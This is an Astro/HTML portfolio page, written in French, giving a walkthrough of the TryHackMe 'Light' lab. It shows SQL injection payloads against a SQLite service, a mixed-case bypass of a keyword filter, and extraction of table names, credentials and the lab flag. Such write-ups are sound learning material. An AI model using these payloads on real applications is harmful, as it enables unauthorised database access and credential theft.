@@ -1,0 +1,416 @@
+
+---
+const base = import.meta.env.BASE_URL;
+const homeUrl = base;
+---
+
+<!doctype html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <meta name="description" content="Write-up TryHackMe Light : exploitation d'une vulnérabilité SQL Injection dans SQLite avec Kali Linux et Netcat." />
+  <title>TryHackMe Light – Mohamed Lakehal</title>
+
+  <style>
+    :root {
+      color-scheme: dark;
+      --bg: #0b1120;
+      --panel: #111c30;
+      --text: #e5edf8;
+      --muted: #a8b6ca;
+      --accent: #55c5bd;
+      --border: #26364e;
+    }
+
+    * { box-sizing: border-box; }
+
+    body {
+      margin: 0;
+      background: var(--bg);
+      color: var(--text);
+      font-family: Arial, sans-serif;
+      line-height: 1.7;
+    }
+
+    header, main, footer {
+      width: min(920px, 92%);
+      margin: auto;
+    }
+
+    header { padding: 42px 0 24px; }
+
+    a { color: var(--accent); }
+
+    .back { text-decoration: none; }
+
+    .tag {
+      display: inline-block;
+      padding: 5px 12px;
+      border: 1px solid var(--border);
+      border-radius: 20px;
+      color: var(--accent);
+      font-size: .85rem;
+    }
+
+    h1 {
+      font-size: clamp(2rem, 5vw, 3.2rem);
+      line-height: 1.2;
+    }
+
+    h2 {
+      margin-top: 20px;
+      color: var(--accent);
+    }
+
+    h3 { margin-top: 26px; }
+
+    .intro, section {
+      background: var(--panel);
+      border: 1px solid var(--border);
+      border-radius: 14px;
+      padding: 24px;
+      margin: 18px 0;
+    }
+
+    .muted { color: var(--muted); }
+
+    code {
+      color: #9ce6d9;
+      overflow-wrap: anywhere;
+    }
+
+    pre {
+      padding: 17px;
+      border-radius: 10px;
+      background: #070d18;
+      border: 1px solid var(--border);
+      overflow-x: auto;
+      white-space: pre-wrap;
+    }
+
+    pre code { color: #d5e5f5; }
+
+    .result {
+      border-left: 3px solid var(--accent);
+      padding: 10px 16px;
+      background: #0b1726;
+      margin: 18px 0;
+      overflow-wrap: anywhere;
+    }
+
+    footer {
+      padding: 30px 0 45px;
+      color: var(--muted);
+    }
+  </style>
+</head>
+
+<body>
+
+<header>
+  <a class="back" href={homeUrl}>← Retour au portfolio</a>
+
+  <p><span class="tag">Cybersécurité · Web Security</span></p>
+
+  <h1>TryHackMe – Light</h1>
+
+  <p class="muted">
+    Exploitation d'une vulnérabilité SQL Injection dans une base de données SQLite avec Kali Linux et Netcat.
+  </p>
+</header>
+
+<main>
+
+  <div class="intro">
+    <h2>Présentation du laboratoire</h2>
+
+    <p>
+      La room Light de TryHackMe permet de découvrir et de mettre en pratique
+      une vulnérabilité de type SQL Injection. L'objectif est d'analyser
+      le comportement d'une application, de découvrir la structure de sa
+      base de données SQLite et de récupérer les informations recherchées.
+    </p>
+
+    <p><strong>Plateforme :</strong> TryHackMe</p>
+    <p><strong>Outils utilisés :</strong> Kali Linux, Netcat</p>
+    <p><strong>Adresse IP de la cible :</strong> 10.128.155.57</p>
+    <p><strong>Port ciblé :</strong> 1337</p>
+  </div>
+
+  <section>
+    <h2>1. Environnement de travail</h2>
+
+    <p>Le laboratoire a été réalisé dans l'environnement suivant :</p>
+
+    <ul>
+      <li>Système d'exploitation : Kali Linux</li>
+      <li>Connexion : VPN TryHackMe</li>
+      <li>Outil de communication : Netcat (nc)</li>
+      <li>Adresse IP de la machine cible : 10.128.155.57</li>
+      <li>Port du service : 1337</li>
+    </ul>
+  </section>
+
+  <section>
+    <h2>2. Vérification de la connexion au laboratoire</h2>
+
+    <p>
+      Avant de commencer, j'ai vérifié que le VPN TryHackMe était actif
+      avec la commande suivante :
+    </p>
+
+    <pre><code>ip a</code></pre>
+
+    <p>
+      Cette commande permet d'afficher les interfaces réseau et leurs
+      adresses IP. L'interface <code>tun0</code> était active, ce qui
+      indiquait que la connexion VPN était établie.
+    </p>
+  </section>
+
+  <section>
+    <h2>3. Connexion au service avec Netcat</h2>
+
+    <p>
+      J'ai utilisé Netcat pour établir une connexion avec le service
+      distant :
+    </p>
+
+    <pre><code>nc -nv 10.128.155.57 1337</code></pre>
+
+    <p>Le serveur a affiché :</p>
+
+    <pre><code>Welcome to the Light database!
+
+Please enter your username:</code></pre>
+
+    <p>J'ai saisi le nom d'utilisateur :</p>
+
+    <pre><code>smokey</code></pre>
+
+    <p>Le service a répondu :</p>
+
+    <pre><code>Password: vYQ5ngPpw8AdUmL
+
+Please enter your username:</code></pre>
+
+    <p>
+      Cette réponse montre que le service interroge une base de données
+      à partir des informations saisies.
+    </p>
+  </section>
+
+  <section>
+    <h2>4. Identification d'une possible injection SQL</h2>
+
+    <p>
+      Pour vérifier comment l'application traite les caractères spéciaux,
+      j'ai saisi une apostrophe simple :
+    </p>
+
+    <pre><code>'</code></pre>
+
+    <p>Le serveur a retourné :</p>
+
+    <pre><code>Error: unrecognized token: "''' LIMIT 30"</code></pre>
+
+    <p>
+      Cette erreur est intéressante : elle révèle que l'application
+      semble intégrer directement la saisie dans une requête SQL.
+      L'ajout d'une apostrophe perturbe la syntaxe de la requête et
+      provoque une erreur provenant du moteur SQLite.
+    </p>
+
+    <div class="result">
+      <strong>Observation :</strong>
+      Cette erreur constitue un indice important d'une possible
+      vulnérabilité SQL Injection.
+    </div>
+  </section>
+
+  <section>
+    <h2>5. Identification du filtre SQL</h2>
+
+    <p>
+      J'ai testé le mot-clé SQL <code>SELECT</code> :
+    </p>
+
+    <pre><code>SELECT</code></pre>
+
+    <p>Résultat :</p>
+
+    <pre><code>Ahh there is a word in there I don't like :(</code></pre>
+
+    <p>J'ai ensuite testé :</p>
+
+    <pre><code>UNION</code></pre>
+
+    <p>Résultat :</p>
+
+    <pre><code>Ahh there is a word in there I don't like :(</code></pre>
+
+    <p>
+      L'application semble utiliser un filtre qui bloque certains
+      mots-clés SQL, notamment <code>SELECT</code> et <code>UNION</code>.
+      Il fallait donc comprendre le fonctionnement de ce filtre
+      pour poursuivre l'analyse.
+    </p>
+  </section>
+
+  <section>
+    <h2>6. Contournement du filtre et découverte des tables</h2>
+
+    <p>
+      J'ai essayé d'utiliser une combinaison de majuscules et de
+      minuscules dans les mots-clés SQL afin de contourner le filtre.
+    </p>
+
+    <p>La requête utilisée était :</p>
+
+    <pre><code>' UnION SeLECT name FROM sqlite_master WHERE type='table</code></pre>
+
+    <p>Résultat obtenu :</p>
+
+    <div class="result">
+      <strong>Table découverte :</strong>
+      <code>admintable</code>
+    </div>
+
+    <p>
+      La table <code>sqlite_master</code> permet de consulter les
+      informations sur les objets de la base SQLite, notamment les tables.
+      Cette étape m'a permis d'identifier la table <code>admintable</code>.
+    </p>
+  </section>
+
+  <section>
+    <h2>7. Extraction des noms d'utilisateurs</h2>
+
+    <p>
+      Après avoir découvert la table <code>admintable</code>, j'ai
+      cherché à identifier les utilisateurs qu'elle contenait.
+    </p>
+
+    <p>J'ai utilisé la requête suivante :</p>
+
+    <pre><code>' UnION SeLECT group_concat(username) FROM admintable '</code></pre>
+
+    <p>Résultat obtenu :</p>
+
+    <div class="result">
+      <strong>Utilisateurs trouvés :</strong>
+      <code>TryHackMeAdmin,flag</code>
+    </div>
+
+    <ul>
+      <li>
+        <code>group_concat(username)</code> : rassemble les valeurs
+        de la colonne username dans une seule chaîne de caractères.
+      </li>
+      <li>
+        <code>FROM admintable</code> : indique la table dans laquelle
+        effectuer la recherche.
+      </li>
+    </ul>
+
+    <p>Deux entrées ont été découvertes :</p>
+
+    <ol>
+      <li>TryHackMeAdmin</li>
+      <li>flag</li>
+    </ol>
+
+    <p>
+      La première correspond au compte administrateur recherché.
+      La deuxième indique qu'une entrée contient le flag du laboratoire.
+    </p>
+  </section>
+
+  <section>
+    <h2>8. Extraction des mots de passe et du flag</h2>
+
+    <p>
+      Pour récupérer les valeurs associées aux utilisateurs,
+      j'ai exécuté la requête suivante :
+    </p>
+
+    <pre><code>' UnION SeLECT group_concat(password) FROM admintable '</code></pre>
+
+    <p>Résultat obtenu :</p>
+
+    <pre><code>Password: mamZtAuMlrsEy5bp6q17,THM&#123;SQLit3_InJ3cTion_is_SimplE_nO?&#125;</code></pre>
+
+    <p>
+      La fonction <code>group_concat(password)</code> rassemble
+      les valeurs de la colonne password dans un seul résultat.
+    </p>
+
+    <p>
+      En comparant ce résultat avec la liste des utilisateurs obtenue
+      précédemment, j'ai pu associer les informations récupérées.
+    </p>
+  </section>
+
+  <section>
+    <h2>9. Réponses finales du laboratoire</h2>
+
+    <p>Les informations récupérées pendant l'exploitation sont :</p>
+
+    <h3>Nom d'utilisateur administrateur</h3>
+
+    <div class="result">
+      <code>TryHackMeAdmin</code>
+    </div>
+
+    <h3>Mot de passe administrateur</h3>
+
+    <div class="result">
+      <code>mamZtAuMlrsEy5bp6q17</code>
+    </div>
+
+    <h3>Flag</h3>
+
+    <div class="result">
+      <code>THM&#123;SQLit3_InJ3cTion_is_SimplE_nO?&#125;</code>
+    </div>
+  </section>
+
+  <section>
+    <h2>10. Conclusion</h2>
+
+    <p>
+      Ce laboratoire m'a permis de comprendre le fonctionnement d'une
+      vulnérabilité SQL Injection dans une application utilisant SQLite.
+      J'ai appris à analyser les réponses d'un service, à identifier
+      une erreur SQL, à observer un mécanisme de filtrage et à découvrir
+      la structure d'une base de données.
+    </p>
+
+    <p>
+      L'utilisation de Netcat m'a également permis de communiquer
+      directement avec le service distant et de réaliser les différentes
+      étapes de l'analyse.
+    </p>
+
+    <p><strong>Compétences pratiquées :</strong></p>
+
+    <ul>
+      <li>Utilisation de Kali Linux et Netcat</li>
+      <li>Connexion à un laboratoire TryHackMe via VPN</li>
+      <li>Identification d'une vulnérabilité SQL Injection</li>
+      <li>Analyse des erreurs SQL</li>
+      <li>Découverte des tables d'une base SQLite</li>
+      <li>Extraction de données dans un environnement de laboratoire</li>
+    </ul>
+  </section>
+
+</main>
+
+<footer>
+  <p>Mohamed Lakehal – Ingénieur Infrastructure</p>
+  <a href={homeUrl}>Retour au portfolio</a>
+</footer>
+
+</body>
+</html>
